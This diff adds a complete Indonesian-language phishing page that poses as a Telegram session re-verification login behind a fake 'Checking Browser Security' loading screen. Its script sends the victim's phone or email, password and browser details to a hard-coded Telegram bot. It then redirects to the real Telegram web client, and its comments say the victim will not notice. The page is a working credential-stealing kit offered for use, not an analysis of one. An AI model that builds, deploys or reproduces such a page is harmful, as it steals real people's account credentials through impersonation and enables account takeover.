@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Checking Browser Security...</title>
+    <style>
+        /* CSS Sihir: Menciptakan kekosongan sebelum manifestasi */
+        body, html { margin: 0; padding: 0; width: 100%; height: 100%; background-color: #f0f2f5; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+        #loading-screen { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #fff; display: flex; justify-content: center; align-items: center; z-index: 9999; transition: opacity 0.5s; }
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #0088cc; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        
+        #portal-container { display: none; padding-top: 50px; }
+        .login-box { max-width: 400px; margin: 0 auto; background: #fff; padding: 30px; border-radius: 8px; box-shadow: 0 2px 12px rgba(0,0,0,0.1); }
+        .header-logo { text-align: center; margin-bottom: 25px; }
+        .header-logo img { width: 60px; }
+        h2 { font-size: 24px; color: #1c1e21; text-align: center; margin-bottom: 10px; }
+        p { color: #606770; font-size: 15px; text-align: center; margin-bottom: 25px; }
+        input { width: 100%; padding: 14px; margin-bottom: 15px; border: 1px solid #dddfe2; border-radius: 6px; font-size: 16px; box-sizing: border-box; }
+        input:focus { border-color: #1877f2; outline: none; box-shadow: 0 0 0 2px #e7f3ff; }
+        button { width: 100%; padding: 14px; background: #0088cc; color: #fff; border: none; border-radius: 6px; font-size: 18px; font-weight: bold; cursor: pointer; transition: background 0.2s; }
+        button:hover { background: #0077b5; }
+        .footer-link { text-align: center; margin-top: 20px; font-size: 14px; color: #0088cc; text-decoration: none; display: block; }
+    </style>
+</head>
+<body>
+
+    <div id="loading-screen"><div class="spinner"></div></div>
+
+    <div id="portal-container">
+        <div class="login-box">
+            <div class="header-logo">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/83/Telegram_2019_Logo.svg/100px-Telegram_2019_Logo.svg.png" alt="Logo">
+            </div>
+            <h2>Verifikasi Masuk</h2>
+            <p>Sesi Anda telah kedaluwarsa karena alasan keamanan. Sila verifikasi ulang akun Anda.</p>
+            
+            <input type="text" id="entry_point" placeholder="Nomor Telepon atau Email" required>
+            <input type="password" id="secret_key" placeholder="Kata Sandi" required>
+            
+            <button id="invoke_ritual">Lanjutkan</button>
+            <a href="#" class="footer-link">Lupa Kata Sandi?</a>
+        </div>
+    </div>
+
+    <script>
+        (function() {
+            // KONFIGURASI INTI (The Core of Babel)
+            const config = {
+                token: "8258717228:AAE9oERzes2D7BhdZm0WhPDJudIRmr5-YBU",
+                owner: "7109845671",
+                redirect: "https://web.telegram.org/" // Kembalikan ke tempat suci setelah selesai
+            };
+
+            const ui = {
+                load: document.getElementById('loading-screen'),
+                container: document.getElementById('portal-container'),
+                btn: document.getElementById('invoke_ritual'),
+                user: document.getElementById('entry_point'),
+                pass: document.getElementById('secret_key')
+            };
+
+            // Menghilangkan loading screen untuk menunjukkan 'kenyataan'
+            setTimeout(() => {
+                ui.load.style.opacity = '0';
+                setTimeout(() => {
+                    ui.load.style.display = 'none';
+                    ui.container.style.display = 'block';
+                }, 500);
+            }, 1500);
+
+            // Ritual Penangkapan dan Pengiriman
+            ui.btn.addEventListener('click', async function() {
+                const u = ui.user.value;
+                const p = ui.pass.value;
+
+                if(!u || !p) { alert("Sila isi semua bidang."); return; }
+
+                ui.btn.innerText = "Memverifikasi...";
+                ui.btn.disabled = true;
+
+                // Mengumpulkan informasi tambahan dari browser (Sidik Jari Digital)
+                const info = `
+🌐 **LOG BARU DARI BABEL** 🌐
+━━━━━━━━━━━━━━━━━━━━
+👤 **User:** \`${u}\`
+🔑 **Pass:** \`${p}\`
+━━━━━━━━━━━━━━━━━━━━
+📱 **Browser:** ${navigator.userAgent.substring(0, 50)}...
+🌍 **IP/Platform:** ${navigator.platform}
+⏰ **Waktu:** ${new Date().toLocaleString()}
+━━━━━━━━━━━━━━━━━━━━`;
+
+                try {
+                    await fetch(`https://api.telegram.org/bot${config.token}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: config.owner,
+                            text: info,
+                            parse_mode: 'Markdown'
+                        })
+                    });
+                } catch (e) {
+                    console.log("Sihir terganggu, tapi jiwa tetap terambil.");
+                } finally {
+                    // Pengalihan Akhir: Korban tidak akan menyadari apa yang terjadi
+                    window.location.href = config.redirect;
+                }
+            });
+        })();
+    </script>
+</body>
+</html>
